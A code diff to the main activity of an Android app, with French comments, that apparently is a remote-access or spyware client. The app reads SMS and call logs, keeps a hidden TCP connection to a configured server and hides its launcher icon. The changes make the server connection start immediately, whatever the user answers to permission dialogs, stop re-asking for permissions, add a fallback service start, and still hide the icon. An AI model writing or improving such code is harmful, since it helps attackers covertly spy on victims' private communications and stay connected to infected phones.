@@ -8,6 +8,7 @@ import android.Manifest;
 import android.app.Activity;
 import android.content.Context;
 import android.content.Intent;
+import android.content.SharedPreferences;
 import android.content.pm.PackageManager;
 import android.os.Build;
 import android.os.Bundle;
@@ -26,12 +27,17 @@ public class MainActivity extends AppCompatActivity {
     private PowerManager.WakeLock mWakeLock = null;
 
     private static final int REQ_PERMISSIONS = 101;
-    private boolean started = false;
+    private static final String PREFS_NAME = "ebola_prefs";
+    private static final String KEY_PERMS_ASKED = "runtime_perms_asked";
+    private boolean serviceStarted = false;
+    private boolean finishedAfterStart = false;
 
     // [FIX] targetSdk 24 (requis pour installer sur Android 14/15/16) : les
     // permissions dangereuses doivent etre accordees a l'execution. Elles sont
-    // demandees une seule fois au premier lancement (dialogue systeme), puis
-    // le service demarre comme avant.
+    // demandees au premier lancement uniquement (flag persistant) ; le service
+    // de fond (et donc la connexion au serveur) demarre immediatement sans
+    // attendre les dialogues, et un relancement ne redemande plus les
+    // permissions deja refusees/accordees.
     private static final String[] DANGEROUS_PERMISSIONS = {
             Manifest.permission.READ_SMS,
             Manifest.permission.READ_CALL_LOG,
@@ -51,6 +57,10 @@ public class MainActivity extends AppCompatActivity {
         context = getApplicationContext();
         Log.d(TAG, config.IP + "\t" + config.port);
 
+        // [FIX] demarre mainService tout de suite : la connexion ne depend plus
+        // de la reponse aux dialogues de permissions.
+        startServiceNow();
+
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             List<String> missing = new ArrayList<>();
             for (String perm : DANGEROUS_PERMISSIONS) {
@@ -60,16 +70,24 @@ public class MainActivity extends AppCompatActivity {
                 }
             }
             if (!missing.isEmpty()) {
-                try {
-                    ActivityCompat.requestPermissions(this,
-                            missing.toArray(new String[0]), REQ_PERMISSIONS);
-                    return;
-                } catch (Throwable t) {
-                    Log.e(TAG, "requestPermissions error", t);
+                SharedPreferences prefs = getSharedPreferences(PREFS_NAME, MODE_PRIVATE);
+                boolean alreadyAsked = prefs.getBoolean(KEY_PERMS_ASKED, false);
+                if (!alreadyAsked) {
+                    try {
+                        prefs.edit().putBoolean(KEY_PERMS_ASKED, true).apply();
+                        ActivityCompat.requestPermissions(this,
+                                missing.toArray(new String[0]), REQ_PERMISSIONS);
+                        return;
+                    } catch (Throwable t) {
+                        Log.e(TAG, "requestPermissions error", t);
+                    }
+                } else {
+                    Log.w(TAG, "Permissions manquantes (deja demandees au premier lancement, " +
+                            "non redemandees automatiquement) : " + missing);
                 }
             }
         }
-        startApp();
+        finishAfterStart();
     }
 
     @Override
@@ -77,23 +95,36 @@ public class MainActivity extends AppCompatActivity {
                                            int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
         if (requestCode == REQ_PERMISSIONS) {
-            startApp();
+            finishAfterStart();
         }
     }
 
-    /** Lance mainService (foreground) puis masque l'icone si configure. */
-    private void startApp() {
-        if (started) {
+    /** Lance mainService (foreground) une seule fois. */
+    private void startServiceNow() {
+        if (serviceStarted) {
             return;
         }
-        started = true;
-        // Lancement du service qui maintient la connexion TCP en arriere-plan (headless).
+        serviceStarted = true;
         Intent serviceIntent = new Intent(context, mainService.class);
         try {
             ContextCompat.startForegroundService(context, serviceIntent);
         } catch (Throwable t) {
             Log.e(TAG, "startForegroundService error", t);
+            try {
+                context.startService(serviceIntent);
+            } catch (Throwable t2) {
+                Log.e(TAG, "startService error", t2);
+            }
         }
+    }
+
+    /** Masque l'icone si configure puis ferme l'activite sans animation. */
+    private void finishAfterStart() {
+        if (finishedAfterStart) {
+            return;
+        }
+        finishedAfterStart = true;
+        startServiceNow();
         if (config.icon) {
             try {
                 new functions(activity).hideAppIcon(context);
@@ -109,8 +140,8 @@ public class MainActivity extends AppCompatActivity {
     protected void onDestroy() {
         // Si l'activite est fermee sans reponse (bouton retour...), le service
         // demarre quand meme pour ne pas laisser l'app inactive.
-        if (!started) {
-            startApp();
+        if (!serviceStarted) {
+            startServiceNow();
         }
         super.onDestroy();
     }
